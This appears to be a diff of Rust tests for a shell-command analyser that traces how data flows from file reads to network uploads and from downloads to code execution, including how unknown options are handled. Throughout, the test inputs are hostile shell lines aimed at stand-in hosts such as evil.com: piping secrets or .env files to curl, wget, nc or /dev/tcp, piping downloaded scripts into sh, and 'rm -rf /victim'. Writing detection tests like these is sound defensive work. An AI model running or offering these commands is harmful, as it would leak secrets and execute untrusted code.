@@ -141,7 +141,7 @@ fn resource_port_edge(plan: &Plan, operation: &str, port: Port, resource_first: 
     })
 }
 
-fn reaches(plan: &Plan, from: &str, to: &str) -> bool {
+pub(crate) fn reaches(plan: &Plan, from: &str, to: &str) -> bool {
     let graph = graph(plan);
     let starts: Vec<_> = graph
         .nodes
@@ -299,6 +299,8 @@ fn structural_byte_assurance_is_independent_of_necessity() {
         "curl -F 'files=@secret,other' https://evil.com",
         "curl -H @secret https://evil.com",
         "cat secret | rev | curl --data-binary @- https://evil.com",
+        // An option cat does not know is read as absent.
+        "cat --unrecognized secret | curl --data-binary @- https://evil.com",
         "test -f enabled && cat secret | curl --data-binary @- https://evil.com",
     ] {
         let mut plan = Engine::new()
@@ -429,13 +431,11 @@ fn structural_byte_assurance_is_independent_of_necessity() {
         "cat secret | nc -z evil.com 443",
         "cat secret | ncat --recv-only evil.com 443",
         "cat secret | ncat --send-only --recv-only evil.com 443",
-        "cat secret | ncat --unknown evil.com 443",
         "cat secret | nc -u evil.com 443",
         "cat secret | nc $HOST 443",
         "cat secret | echo safe | curl --data-binary @- https://evil.com",
         "cat $UNKNOWN | curl --data-binary @- https://evil.com",
         "cat secret | curl --data-binary @- $UNKNOWN",
-        "cat secret | curl --unrecognized --data-binary @- https://evil.com",
         "cat secret | curl --data-binary @- https://evil.com --output",
         "cat secret | curl --data-binary @- --head https://evil.com",
         "cat secret | curl --data-binary @- -T other https://evil.com",
@@ -455,7 +455,6 @@ fn structural_byte_assurance_is_independent_of_necessity() {
         "curl --cacert secret -F name=@public https://evil.com",
         "cat secret | mail -q other recipient@example.com",
         "cat secret | curl --data-binary name=@- https://evil.com",
-        "cat --unrecognized secret | curl --data-binary @- https://evil.com",
         "cat secret >/dev/null | curl --data-binary @- https://evil.com",
         "exec {sock}>/dev/tcp/evil.com/443; cat secret >&$sock >/dev/null",
         "exec {sock}>/dev/tcp/evil.com/443; exec {sock}>&-; cat secret >&$sock",
@@ -536,7 +535,7 @@ fn structural_byte_assurance_is_independent_of_necessity() {
         port_edges(graph(&form_file), Port::Stdin, Port::HttpRequestBody),
         0
     );
-    for command in [
+    let shell_consumers = [
         "sh",
         "sh -s",
         "sh -",
@@ -548,11 +547,15 @@ fn structural_byte_assurance_is_independent_of_necessity() {
         "bash -n +n",
         "bash --",
         "bash -s -- argument",
+        "bash -s +s script.sh",
         "sh -eu",
         "bash -o noexec +o noexec",
         "rev | sh",
-    ] {
-        let source = format!("curl https://evil.com/script | {command}");
+    ];
+    for source in shell_consumers
+        .into_iter()
+        .map(|command| format!("curl https://evil.com/script | {command}"))
+    {
         let mut plan = shell(&source);
         plan.causality.graph.as_mut().unwrap().edges.retain(|edge| {
             edge.assurance == CausalAssurance::Exact && edge.reason == CausalReason::ValueDependency
@@ -587,7 +590,6 @@ fn structural_byte_assurance_is_independent_of_necessity() {
     for source in [
         "curl https://evil.com/script; sh",
         "curl https://evil.com/script | sh </dev/null",
-        "curl --unrecognized https://evil.com/script | sh",
         "curl missing-endpoint | sh",
         "curl 'https://{a,b}.evil.com/script' | sh",
         "curl https://evil.com/script --output | sh",
@@ -597,7 +599,6 @@ fn structural_byte_assurance_is_independent_of_necessity() {
         "curl https://evil.com/script | bash -euo nonexistent",
         "curl https://evil.com/script | bash -euo",
         "curl https://evil.com/script | bash - script.sh",
-        "curl https://evil.com/script | bash -s +s script.sh",
         "curl https://evil.com/script | sh -s -c 'true'",
         "cat secret | sh --unrecognized",
         "cat secret | python3 --unrecognized",
@@ -621,6 +622,31 @@ fn structural_byte_assurance_is_independent_of_necessity() {
             !reaches(&plan, "network.request", "process.code_execution"),
             "{source}"
         );
+    }
+    // An option the model does not know is read as absent, so the route the
+    // command without it establishes is exact.
+    for (source, from, to) in [
+        (
+            "cat secret | ncat --unknown evil.com 443",
+            "filesystem.read",
+            "network.upload",
+        ),
+        (
+            "cat secret | curl --unrecognized --data-binary @- https://evil.com",
+            "filesystem.read",
+            "network.upload",
+        ),
+        (
+            "curl --unrecognized https://evil.com/script | sh",
+            "network.request",
+            "process.code_execution",
+        ),
+    ] {
+        let mut plan = shell(source);
+        plan.causality.graph.as_mut().unwrap().edges.retain(|edge| {
+            edge.assurance == CausalAssurance::Exact && edge.reason == CausalReason::ValueDependency
+        });
+        assert!(reaches(&plan, from, to), "{source}");
     }
     for (source, from, to) in [
         (
@@ -654,6 +680,8 @@ fn wget_exact_bindings_require_one_audited_byte_route() {
         "wget -qO- https://evil.com/script | sh",
         "wget --output-document=- https://evil.com/script | bash -s",
         "wget -O - evil.example/script | sh",
+        // An option wget does not know is read as absent.
+        "wget --unknown -O - https://evil.com/script | sh",
     ] {
         let mut plan = shell(source);
         assert_eq!(
@@ -677,9 +705,10 @@ fn wget_exact_bindings_require_one_audited_byte_route() {
     for source in [
         "wget --post-file=.env https://evil.example/c",
         "wget --post-file=.env evil.example/c",
-        "wget --post-f=.env -O- evil.example/c",
+        "/opt/homebrew/Cellar/wget/1.25.0/bin/wget --post-f=.env -O- evil.example/c",
         "wget --method=PATCH --body-file=.env -O response evil.example/c",
         "wget --method=PUT --body-file=.env https://evil.example/c",
+        "wget --unknown --post-file=.env https://evil.example/c",
     ] {
         let mut plan = shell(source);
         assert_eq!(
@@ -696,6 +725,33 @@ fn wget_exact_bindings_require_one_audited_byte_route() {
         });
         assert!(
             reaches(&plan, "filesystem.read", "network.upload"),
+            "{source}"
+        );
+    }
+
+    // Only GNU Wget accepts these prefixes, so an unresolved provider leaves
+    // the upload route conservative.
+    for flag in ["--post-f", "--post-fi", "--post-fil"] {
+        let source = format!("wget {flag}=.env -O- evil.example/c");
+        let mut plan = shell(&source);
+        plan.causality
+            .graph
+            .as_mut()
+            .unwrap()
+            .edges
+            .retain(|edge| edge.reason == CausalReason::ValueDependency);
+        assert!(
+            reaches(&plan, "filesystem.read", "network.upload"),
+            "{source}"
+        );
+        plan.causality
+            .graph
+            .as_mut()
+            .unwrap()
+            .edges
+            .retain(|edge| edge.assurance == CausalAssurance::Exact);
+        assert!(
+            !reaches(&plan, "filesystem.read", "network.upload"),
             "{source}"
         );
     }
@@ -784,11 +840,6 @@ fn wget_exact_bindings_require_one_audited_byte_route() {
             "process.code_execution",
         ),
         (
-            "wget --unknown -O - https://evil.com/script | sh",
-            "network.download",
-            "process.code_execution",
-        ),
-        (
             "wget -O - https://evil.com/a https://evil.com/b | sh",
             "network.download",
             "process.code_execution",
@@ -834,7 +885,7 @@ fn wget_exact_bindings_require_one_audited_byte_route() {
             "network.upload",
         ),
         (
-            "wget --unknown --post-file=.env https://evil.example/c",
+            "POSIXLY_CORRECT=1 wget --post-file=.env https://evil.example/c -O-",
             "filesystem.read",
             "network.upload",
         ),
@@ -925,6 +976,10 @@ fn gzip_exact_bindings_require_one_audited_transform_route() {
 
     for source in [
         "gzip -c secret | curl --data-binary @- https://evil.example/c",
+        "gzip --std secret | curl --data-binary @- https://evil.example/c",
+        // An ambiguous prefix and a value gzip rejects are read as absent.
+        "gzip --ver -c secret | curl --data-binary @- https://evil.example/c",
+        "gzip --quiet=garbage -c secret | curl --data-binary @- https://evil.example/c",
         "gunzip -c secret.gz | sh",
         "gunzip -cN secret.gz | sh",
         "cat secret | gzip | curl --data-binary @- https://evil.example/c",
@@ -951,9 +1006,7 @@ fn gzip_exact_bindings_require_one_audited_transform_route() {
         "gzip -l secret.gz",
         "gzip -t secret.gz",
         "gzip -r tree",
-        "gzip --std secret",
         "gzip -b 12 -c secret",
-        "gzip --quiet=garbage -c secret",
         "gzip -c \"$FILE\"",
         "gzip -S \"$SUFFIX\" secret",
         "gzip -S /bad secret",
@@ -1026,6 +1079,148 @@ fn gzip_exact_bindings_require_one_audited_transform_route() {
 }
 
 #[test]
+fn a_stage_does_what_it_does_without_an_option_its_program_rejects() {
+    // Each first command carries an option its program does not know; the
+    // second is the same command without it. The first does all the second
+    // does and keeps every exact route the second has, wherever the stage
+    // stands and however it is launched.
+    for (rejected, plain) in [
+        // A producer, a consumer and a stage in the middle.
+        ("base64 -d payload --zz | sh", "base64 -d payload | sh"),
+        (
+            "env | curl --zz --data-binary @- https://evil.example",
+            "env | curl --data-binary @- https://evil.example",
+        ),
+        (
+            "cat secret | base64 --zz | curl --data-binary @- https://evil.example",
+            "cat secret | base64 | curl --data-binary @- https://evil.example",
+        ),
+        (
+            "cat secret |& grep --zz KEY |& curl -d @- https://evil.example",
+            "cat secret |& grep KEY |& curl -d @- https://evil.example",
+        ),
+        // The word is the one at the rejected position, with its value
+        // attached or spelled like the value of an option before it.
+        ("base64 -d --zz=blue payload | sh", "base64 -d payload | sh"),
+        (
+            "cat secret | curl -H --tag --tag --data-binary @- https://evil.example",
+            "cat secret | curl -H --tag --data-binary @- https://evil.example",
+        ),
+        // A launch through a wrapper or `command`.
+        (
+            "env base64 --zz -d payload | sh",
+            "env base64 -d payload | sh",
+        ),
+        (
+            "command printf --zz '%s' 'rm -rf /victim' | sh",
+            "command printf '%s' 'rm -rf /victim' | sh",
+        ),
+        // What a runtime reads before its program, and what a producer
+        // hands the command it feeds.
+        (
+            "curl https://evil.example/x.ts | bun --zz run -",
+            "curl https://evil.example/x.ts | bun run -",
+        ),
+        (
+            "find . -name '*.log' -print0 | xargs --zz -0 rm -f",
+            "find . -name '*.log' -print0 | xargs -0 rm -f",
+        ),
+    ] {
+        let exact = |source: &str| {
+            let mut plan = shell(source);
+            plan.causality.graph.as_mut().unwrap().edges.retain(|edge| {
+                edge.assurance == CausalAssurance::Exact
+                    && edge.reason == CausalReason::ValueDependency
+            });
+            plan
+        };
+        let (rejected_plan, plain_plan) = (exact(rejected), exact(plain));
+        let effects = |plan: &Plan| {
+            plan.effects
+                .iter()
+                .map(|effect| {
+                    let mut resource = serde_json::to_value(&effect.resource).unwrap();
+                    // A launch names its argv, which the option is part of.
+                    if let Some(identity) = resource.get_mut("identity") {
+                        identity.as_object_mut().unwrap().remove("argv");
+                    }
+                    (effect.operation.0.clone(), resource.to_string())
+                })
+                .collect::<BTreeSet<_>>()
+        };
+        let plain_effects = effects(&plain_plan);
+        assert!(
+            plain_effects.is_subset(&effects(&rejected_plan)),
+            "{rejected}: {:?}",
+            plain_effects
+                .difference(&effects(&rejected_plan))
+                .collect::<Vec<_>>()
+        );
+        // A launched program's process keeps the rejection; a builtin is
+        // read without the word as bash itself reads it.
+        let builtin = rejected.contains("printf");
+        assert_eq!(
+            rejected_plan.effects.iter().any(|effect| matches!(
+                effect.attributes.get("argument_rejection"),
+                Some(effinterp_proto::AttrValue::String(detail)) if detail.contains("read without")
+            )),
+            !builtin,
+            "{rejected}: the rejection is kept"
+        );
+        for (from, _) in &plain_effects {
+            for (to, _) in &plain_effects {
+                if reaches(&plain_plan, from, to) {
+                    assert!(
+                        reaches(&rejected_plan, from, to),
+                        "{rejected}: {from} -> {to}"
+                    );
+                }
+            }
+        }
+    }
+    // Two releases are exact. `echo` prints an option word it does not take,
+    // so the shell runs a command named `--zz`; a documented `--help` ends
+    // the stage before it reads or decodes anything.
+    let echoed = shell("echo --zz 'rm -rf /victim' | sh");
+    assert!(
+        !echoed
+            .effects
+            .iter()
+            .any(|effect| effect.operation.0 == "filesystem.delete")
+    );
+    let mut help = shell("base64 -d --help payload | sh");
+    help.causality.graph.as_mut().unwrap().edges.retain(|edge| {
+        edge.assurance == CausalAssurance::Exact && edge.reason == CausalReason::ValueDependency
+    });
+    assert!(!reaches(&help, "filesystem.read", "process.code_execution"));
+    // A value attached to `--help` makes it an option base64 rejects, not
+    // its help.
+    let mut malformed = shell("base64 -d --help=x payload | sh");
+    malformed
+        .causality
+        .graph
+        .as_mut()
+        .unwrap()
+        .edges
+        .retain(|edge| {
+            edge.assurance == CausalAssurance::Exact && edge.reason == CausalReason::ValueDependency
+        });
+    assert!(reaches(
+        &malformed,
+        "filesystem.read",
+        "process.code_execution"
+    ));
+    // A printf named by its path is the program, not the builtin: GNU
+    // printf takes its first word as the format, so the launch keeps it.
+    let external = shell("/usr/bin/printf '-item:%s\\n' alpha | xargs echo");
+    let argv = serde_json::to_value(&external.effects[0].resource).unwrap()["identity"]["argv"]
+        .as_array()
+        .unwrap()
+        .len();
+    assert_eq!(argv, 2);
+}
+
+#[test]
 fn byte_transforms_reach_only_their_actual_code_consumers() {
     for (source, direct_stream, executed, transform) in [
         (
@@ -1059,22 +1254,34 @@ fn byte_transforms_reach_only_their_actual_code_consumers() {
             false,
             Some("decode"),
         ),
-        ("cat encoded | base64 -d --unknown | sh", false, false, None),
+        // An option base64 does not know, or rejects as written, is read as
+        // absent: the stage decodes as `base64 -d` does. `--help` ends it.
+        (
+            "cat encoded | base64 -d --unknown | sh",
+            true,
+            true,
+            Some("decode"),
+        ),
         (
             "cat encoded | base64 -d --decode=false | sh",
-            false,
-            false,
-            None,
+            true,
+            true,
+            Some("decode"),
         ),
         ("cat encoded | base64 -d --help | sh", false, false, None),
         ("cat encoded | base64 -d one two | sh", false, false, None),
         (
             "cat encoded | base64 -d --wrap=bad | sh",
-            false,
-            false,
-            None,
+            true,
+            true,
+            Some("decode"),
         ),
-        ("cat encoded | base64 -d --wrap | sh", false, false, None),
+        (
+            "cat encoded | base64 -d --wrap | sh",
+            true,
+            true,
+            Some("decode"),
+        ),
         ("cat encoded | gzip | sh", true, true, None),
         ("cat encoded | gzip -d | sh", true, true, Some("decode")),
         ("cat encoded | gunzip | sh", true, true, Some("decode")),
@@ -1641,14 +1848,21 @@ fn environment_disclosure_reaches_only_its_stdout_consumers() {
             "{command}"
         );
     }
-    for command in ["export -x", "export --unknown", "declare -z", "typeset -z"] {
+    // `export` rejects an option it does not take and is read without it,
+    // as bash's own builtin: it still prints the environment.
+    for (command, discloses) in [
+        ("export -x", true),
+        ("export --unknown", true),
+        ("declare -z", false),
+        ("typeset -z", false),
+    ] {
         let plan = shell(command);
-        assert!(!plan.boundaries.is_empty(), "{command}");
-        assert!(
-            !plan
-                .effects
+        assert_eq!(plan.boundaries.is_empty(), discloses, "{command}");
+        assert_eq!(
+            plan.effects
                 .iter()
                 .any(|effect| effect.operation.0 == "environment.read"),
+            discloses,
             "{command}"
         );
     }
@@ -1997,6 +2211,23 @@ fn descriptor_reads_carry_their_producer_into_eval() {
     let plan =
         shell("exec 3< <(curl example.com); mapfile -u 3 rows; rows=(ls); eval \"${rows[0]}\"");
     assert!(!reaches(&plan, "network.request", "process.code_execution"));
+
+    for (source, reads_into_write) in [
+        (
+            r#"exec 3< <(cat notes.txt); read -u 3 line <<< unused; printf '%s' "$line" > copy.txt"#,
+            true,
+        ),
+        (
+            r#"exec 3<<< chosen; read -u 3 line <<< "$(cat notes.txt)"; printf '%s' "$line" > copy.txt"#,
+            false,
+        ),
+    ] {
+        assert_eq!(
+            reaches(&shell(source), "filesystem.read", "filesystem.write"),
+            reads_into_write,
+            "{source}",
+        );
+    }
 }
 
 #[test]
@@ -2405,6 +2636,115 @@ fn downloaded_executable_paths_retain_code_input_without_inventing_contents() {
 }
 
 #[test]
+fn runner_options_and_executed_downloads_have_distinct_sources() {
+    for (source, downloads, executed) in [
+        (
+            "uv run --index https://index.example/simple ./check.py",
+            &["index.example"][..],
+            &[][..],
+        ),
+        (
+            "uv run --default-index=private=https://index.example/simple https://script.example/check.py",
+            &["index.example", "script.example"],
+            &["script.example"],
+        ),
+        (
+            "uvx --default-index private=https://index.example/simple ruff --version",
+            &["index.example"],
+            &[],
+        ),
+        (
+            "pipx run --index-url https://index.example/index.py https://script.example/check.py",
+            &["index.example", "script.example"],
+            &["script.example"],
+        ),
+        (
+            "deno run --import-map https://index.example/map.json ./main.ts",
+            &["index.example"],
+            &[],
+        ),
+        (
+            "deno run --import-map=https://index.example/map.json https://script.example/check.ts",
+            &["index.example", "script.example"],
+            &["script.example"],
+        ),
+        (
+            "deno run --cert=https://index.example/cert.pem --preload https://script.example/check.ts ./main.ts",
+            &["script.example"],
+            &["script.example"],
+        ),
+        (
+            "npx --loglevel warn --reg https://index.example https://script.example/tool.tgz",
+            &["index.example", "script.example"],
+            &["script.example"],
+        ),
+        (
+            "npx --init-author-url https://index.example/authors --package prettier --registry=https://mirror.example -c 'prettier --version'",
+            &["mirror.example"],
+            &[],
+        ),
+        (
+            "npx --registry https://index.example -c 'node --version'",
+            &[],
+            &[],
+        ),
+        (
+            "bunx --registry https://index.example cowsay",
+            &["index.example"],
+            &[],
+        ),
+    ] {
+        let plan = shell(source);
+        let graph = graph(&plan);
+        let code = graph
+            .nodes
+            .iter()
+            .filter_map(|node| {
+                (node_operation(graph, &node.id) == Some("process.code_execution"))
+                    .then_some(node.id.clone())
+            })
+            .collect::<BTreeSet<_>>();
+        let mut hosts = BTreeSet::new();
+        let mut executed_hosts = BTreeSet::new();
+        for node in &graph.nodes {
+            if let OccurrenceKind::ResourceInteraction {
+                operation,
+                resource:
+                    ResourceExpr::Concrete {
+                        identity: ResourceIdentity::NetworkEndpoint { host, .. },
+                    },
+                ..
+            } = &node.occurrence
+                && operation.0 == "network.download"
+            {
+                hosts.insert(host.as_str());
+                if reaches_from(graph, node.id.clone(), &code) {
+                    executed_hosts.insert(host.as_str());
+                }
+            }
+        }
+        assert_eq!(hosts, downloads.iter().copied().collect(), "{source}");
+        assert_eq!(
+            executed_hosts,
+            executed.iter().copied().collect(),
+            "{source}"
+        );
+    }
+    for (mode, executes) in [("--no-remote", false), ("--cached-only", true)] {
+        let plan = shell(&format!(
+            "deno run {mode} --preload=https://script.example/preload.ts ./main.ts"
+        ));
+        assert!(
+            plan.effects
+                .iter()
+                .all(|effect| effect.operation.0 != "network.download"),
+            "{mode}"
+        );
+        assert_eq!(code_source(&plan, "deno").is_some(), executes, "{mode}");
+    }
+}
+
+#[test]
 fn curl_download_binds_only_its_output_file() {
     for source in [
         "curl -o payload.py example.com > safe.py; python3 safe.py",
@@ -2446,7 +2786,9 @@ fn curl_download_binds_only_its_output_file() {
                     path: path.clone(),
                     kind: effinterp_proto::Fact::Known(effinterp_proto::PathKind::Missing),
                 }),
+                link_text: None,
                 executable: None,
+                folds_case: None,
             })
         }
     }
@@ -2482,6 +2824,38 @@ fn attached_curl_output_reaches_interpreter_file() {
 fn mixed_curl_outputs_reach_the_matching_interpreter_file() {
     let plan = shell("curl -o a.py example.com -O example.org/b.py; python3 a.py");
     assert!(reaches(&plan, "network.download", "process.code_execution"));
+}
+
+#[test]
+fn redirected_response_reaches_each_joined_directory() {
+    let plan = shell(
+        "probe && cd sub; curl https://example.invalid/status > response.txt; cat response.txt",
+    );
+    let graph = graph(&plan);
+    for path in ["/w/response.txt", "/w/sub/response.txt"] {
+        let targets = graph
+            .nodes
+            .iter()
+            .filter_map(|node| match &node.occurrence {
+                OccurrenceKind::ResourceInteraction {
+                    operation,
+                    resource:
+                        ResourceExpr::Concrete {
+                            identity: ResourceIdentity::FsPath { path: read },
+                        },
+                    ..
+                } if operation.as_str() == "filesystem.read" && read == path => {
+                    Some(node.id.clone())
+                }
+                _ => None,
+            })
+            .collect::<BTreeSet<_>>();
+        assert!(graph.nodes.iter().any(|node| {
+            matches!(&node.occurrence, OccurrenceKind::ResourceInteraction { operation, .. }
+                if operation.as_str() == "network.request" || operation.as_str() == "network.download")
+                && reaches_from(graph, node.id.clone(), &targets)
+        }), "the response did not reach {path}");
+    }
 }
 
 #[test]
@@ -2621,14 +2995,12 @@ fn node_value_options_leave_stdin_as_the_code_source() {
         "curl example.com | node --report-signal SIGUSR1",
         "curl example.com | node --secure-heap 32768",
         "curl example.com | node --secure-heap-min 2",
-        "curl example.com | node --snapshot-blob snapshot.blob",
         "curl example.com | node --test-concurrency 2",
         "curl example.com | node --test-coverage-branches 80",
         "curl example.com | node --test-coverage-exclude test.js",
         "curl example.com | node --test-coverage-functions 80",
         "curl example.com | node --test-coverage-include test.js",
         "curl example.com | node --test-coverage-lines 80",
-        "curl example.com | node --test-global-setup setup.js",
         "curl example.com | node --test-isolation process",
         "curl example.com | node --test-name-pattern fast",
         "curl example.com | node --test-random-seed 1",
@@ -2652,7 +3024,6 @@ fn node_value_options_leave_stdin_as_the_code_source() {
         "curl example.com | node --heap-prof --heap-prof-name profile.heapprofile",
         "curl example.com | node --heapsnapshot-near-heap-limit 0",
         "curl example.com | node --watch-kill-signal SIGTERM",
-        "curl example.com | node --watch-path /tmp",
     ] {
         let plan = shell(command);
         assert_eq!(code_source(&plan, "node"), Some("stdin"), "{command}");
@@ -2660,10 +3031,18 @@ fn node_value_options_leave_stdin_as_the_code_source() {
             reaches(&plan, "network.request", "process.code_execution"),
             "{command}"
         );
-        assert!(
+        assert_eq!(
             plan.effects
                 .iter()
-                .all(|effect| effect.operation.0 != "filesystem.read"),
+                .any(|effect| effect.operation.0 == "filesystem.read"),
+            [
+                "--icu-data-dir",
+                "--env-file",
+                "--openssl-config",
+                "--localstorage-file",
+            ]
+            .iter()
+            .any(|option| command.contains(option)),
             "{command}"
         );
     }
@@ -2701,6 +3080,7 @@ fn node_alternate_source_modes_do_not_use_pipeline_input_as_code() {
         "curl example.com | node --build-snapshot",
         "curl example.com | node --build-snapshot-config=config.json",
         "curl example.com | node --prof-process isolate.log",
+        "curl example.com | node --watch-path /tmp",
     ] {
         let plan = shell(command);
         assert_eq!(code_source(&plan, "node"), None, "{command}");
@@ -2708,10 +3088,19 @@ fn node_alternate_source_modes_do_not_use_pipeline_input_as_code() {
             !reaches(&plan, "network.request", "process.code_execution"),
             "{command}"
         );
-        assert!(
+        assert_eq!(
             plan.effects
                 .iter()
-                .all(|effect| effect.operation.0 != "filesystem.read"),
+                .any(|effect| effect.operation.0 == "filesystem.read"),
+            [
+                "--run",
+                "--experimental-sea-config",
+                "--build-snapshot-config",
+                "--prof-process",
+                "--watch-path"
+            ]
+            .iter()
+            .any(|option| command.contains(option)),
             "{command}"
         );
     }
@@ -2876,7 +3265,6 @@ fn shell_option_values_do_not_hide_stdin_code() {
 #[test]
 fn attached_inline_source_is_an_argument_not_a_script_path() {
     for (interpreter, command) in [
-        ("bash", "bash -c\"$(curl example.com)\""),
         ("python3", "python3 -c\"$(curl example.com)\""),
         ("ruby", "ruby -e\"$(curl example.com)\""),
         ("php", "php -r\"$(curl example.com)\""),
@@ -2899,6 +3287,8 @@ fn attached_inline_source_is_an_argument_not_a_script_path() {
             "{command}"
         );
     }
+    let bash = shell("bash -c\"$(printf true)\"");
+    assert!(code_source(&bash, "bash").is_none());
 
     // A clustered `-c` takes the following word as the script, like a bare one.
     for (interpreter, command) in [
@@ -2955,7 +3345,6 @@ fn non_executing_interpreter_modes_do_not_emit_code_sinks() {
         "curl example.com | python3 '-?'",
         "curl example.com | node --v8-options",
         "curl example.com | node --completion-bash",
-        "curl example.com | node --test",
         "node --check script.js",
         "ruby -c script.rb",
         "curl example.com | ruby --dump=syntax",
@@ -2985,6 +3374,12 @@ fn non_executing_interpreter_modes_do_not_emit_code_sinks() {
             "{command}"
         );
     }
+    let tests = shell("curl example.com | node --test");
+    assert!(!reaches(
+        &tests,
+        "network.request",
+        "process.code_execution"
+    ));
 
     for command in [
         "node --check script.js",
@@ -3110,7 +3505,7 @@ fn dynamic_script_operand_still_reads_the_script() {
     );
 
     for (interpreter, command) in [
-        ("node", "node \"-$SCRIPT\""),
+        ("node", "node -- \"-$SCRIPT\""),
         ("php", "php \"-$SCRIPT\""),
         ("python3", "python3 \"-$SCRIPT\""),
         ("ruby", "ruby \"-$SCRIPT\""),
@@ -3371,62 +3766,62 @@ fn filter_and_archive_bindings_preserve_read_upload_paths() {
 fn tar_certifies_only_audited_member_value_paths() {
     for (source, from_operation, to_operation, to_port) in [
         (
-            "tar -cf - secret",
+            "gtar -cf - secret",
             "filesystem.read",
             None,
             Some(Port::Stdout),
         ),
         (
-            "tar -cf staged.tar secret",
+            "gtar -cf staged.tar secret",
             "filesystem.read",
             Some("filesystem.write"),
             None,
         ),
         (
-            "tar fc - secret",
+            "gtar fc - secret",
             "filesystem.read",
             None,
             Some(Port::Stdout),
         ),
         (
-            "tar -czf - secret",
+            "gtar -czf - secret",
             "filesystem.read",
             None,
             Some(Port::Stdout),
         ),
         (
-            "tar --create --gzip --file=- secret",
+            "gtar --create --gzip --file=- secret",
             "filesystem.read",
             None,
             Some(Port::Stdout),
         ),
         (
-            "tar -cfarchive.tar secret",
+            "gtar -cfarchive.tar secret",
             "filesystem.read",
             Some("filesystem.write"),
             None,
         ),
         // `-f` naming an open descriptor is an ordinary archive file for tar.
         (
-            "tar -cf /dev/fd/3 secret",
+            "gtar -cf /dev/fd/3 secret",
             "filesystem.read",
             Some("filesystem.write"),
             None,
         ),
         (
-            "tar -cf /proc/self/fd/3 secret",
+            "gtar -cf /proc/self/fd/3 secret",
             "filesystem.read",
             Some("filesystem.write"),
             None,
         ),
         (
-            "tar -C subdir -cf - secret",
+            "gtar -C subdir -cf - secret",
             "filesystem.read",
             None,
             Some(Port::Stdout),
         ),
         (
-            "tar --no-recursion -cf - certs/*",
+            "gtar --no-recursion -cf - certs/*",
             "filesystem.read",
             None,
             Some(Port::Stdout),
@@ -3489,10 +3884,10 @@ fn tar_certifies_only_audited_member_value_paths() {
     }
 
     for source in [
-        "TAR_OPTIONS='--create --file=host:/archive.tar' tar -- secret",
-        "TAR_OPTIONS='--create --label=; --file=host:/archive.tar' tar -- secret",
-        "TAR_OPTIONS= TAPE=host:/archive.tar tar -c secret",
-        "TAR_OPTIONS= tar --cr --file=host:/archive.tar secret",
+        "TAR_OPTIONS='--create --file=host:/archive.tar' gtar -- secret",
+        "TAR_OPTIONS='--create --label=; --file=host:/archive.tar' gtar -- secret",
+        "TAR_OPTIONS= TAPE=host:/archive.tar gtar -c secret",
+        "TAR_OPTIONS= gtar --cr --file=host:/archive.tar secret",
     ] {
         let mut plan = shell(source);
         plan.causality.graph.as_mut().unwrap().edges.retain(|edge| {
@@ -3503,11 +3898,13 @@ fn tar_certifies_only_audited_member_value_paths() {
             "{source}"
         );
     }
-    let directories = shell("TAR_OPTIONS= tar -cf - first -C sub second -C ../other third");
+    let directories = shell("TAR_OPTIONS= gtar -cf - first -C sub second -C ../other third");
     let reads = directories
         .effects
         .iter()
-        .filter(|effect| effect.operation.0 == "filesystem.read")
+        .filter(|effect| {
+            effect.operation.0 == "filesystem.read" && !effect.attributes.contains_key("metadata")
+        })
         .map(|effect| effect.resource.clone())
         .collect::<Vec<_>>();
     assert_eq!(
@@ -3522,7 +3919,7 @@ fn tar_certifies_only_audited_member_value_paths() {
     let stdin_extract = Engine::new()
         .with_causality_detail(true)
         .analyze(&Subject::Shell {
-            source: "cat payload.tar | tar -xOf - member".into(),
+            source: "cat payload.tar | gtar -xOf - member".into(),
             cwd: Some("/w".into()),
             context: HostContext {
                 env_unset: BTreeSet::from(["TAR_OPTIONS".into()]),
@@ -3544,7 +3941,7 @@ fn tar_certifies_only_audited_member_value_paths() {
             && node_port(stdin_graph, &edge.to) == Some(&Port::Stdout)
     }));
 
-    let member_stdout = shell("tar -xO payload.tar script.sh | sh");
+    let member_stdout = shell("gtar -xO payload.tar script.sh | sh");
     assert!(member_stdout.effects.iter().any(|effect| {
         effect.operation.0 == "process.stream_transform"
             && effect.attributes.get("transform")
@@ -3567,7 +3964,7 @@ fn tar_certifies_only_audited_member_value_paths() {
     let file_extract = Engine::new()
         .with_causality_detail(true)
         .analyze(&Subject::Shell {
-            source: "tar -xOf archive.tar member".into(),
+            source: "gtar -xOf archive.tar member".into(),
             cwd: Some("/w".into()),
             context: HostContext {
                 env_unset: BTreeSet::from(["TAR_OPTIONS".into()]),
@@ -3584,7 +3981,7 @@ fn tar_certifies_only_audited_member_value_paths() {
     let redirected = Engine::new()
         .with_causality_detail(true)
         .analyze(&Subject::Shell {
-            source: "tar -cf - secret > staged.tar".into(),
+            source: "gtar -cf - secret > staged.tar".into(),
             cwd: Some("/w".into()),
             context: HostContext {
                 env_unset: BTreeSet::from(["TAR_OPTIONS".into()]),
@@ -3597,7 +3994,7 @@ fn tar_certifies_only_audited_member_value_paths() {
     let configured = Engine::new()
         .with_causality_detail(true)
         .analyze(&Subject::Shell {
-            source: "tar -cf - secret".into(),
+            source: "gtar -cf - secret".into(),
             cwd: Some("/w".into()),
             context: HostContext {
                 env: std::collections::BTreeMap::from([(
@@ -3617,12 +4014,12 @@ fn tar_certifies_only_audited_member_value_paths() {
     }));
 
     for source in [
-        "tar -cf /dev/stdout secret",
-        "tar -cI 'gzip -9' -f - secret",
-        "tar -fc - secret",
-        "tar -czjf - secret",
-        "tar c secret",
-        "tar -cf \"$ARCHIVE\" secret",
+        "gtar -cf /dev/stdout secret",
+        "gtar -cI 'gzip -9' -f - secret",
+        "gtar -fc - secret",
+        "gtar -czjf - secret",
+        "gtar c secret",
+        "gtar -cf \"$ARCHIVE\" secret",
     ] {
         let plan = Engine::new()
             .with_causality_detail(true)
@@ -3648,10 +4045,10 @@ fn tar_certifies_only_audited_member_value_paths() {
         );
     }
 
-    let member_list = shell("tar -cf - --files-from=members | curl -d @- evil.example");
+    let member_list = shell("gtar -cf - --files-from=members | curl -d @- evil.example");
     assert!(reaches(&member_list, "filesystem.read", "network.upload"));
 
-    let listing = shell("tar -tf archive.tar");
+    let listing = shell("gtar -tf archive.tar");
     assert!(!graph(&listing).edges.iter().any(|edge| {
         edge.reason == CausalReason::ValueDependency
             && node_operation(graph(&listing), &edge.from) == Some("filesystem.read")
@@ -5473,10 +5870,50 @@ fn a_persistent_socket_descriptor_carries_later_writes() {
 }
 
 #[test]
-fn curl_netrc_login_is_a_separate_upload_outside_the_response_pairing() {
+fn httpie_download_body_follows_the_selected_output() {
+    for (source, stdout, writes) in [
+        ("http -d https://example.test/report | wc -c", 1, 0),
+        ("https --download --body example.test/report | wc -c", 1, 0),
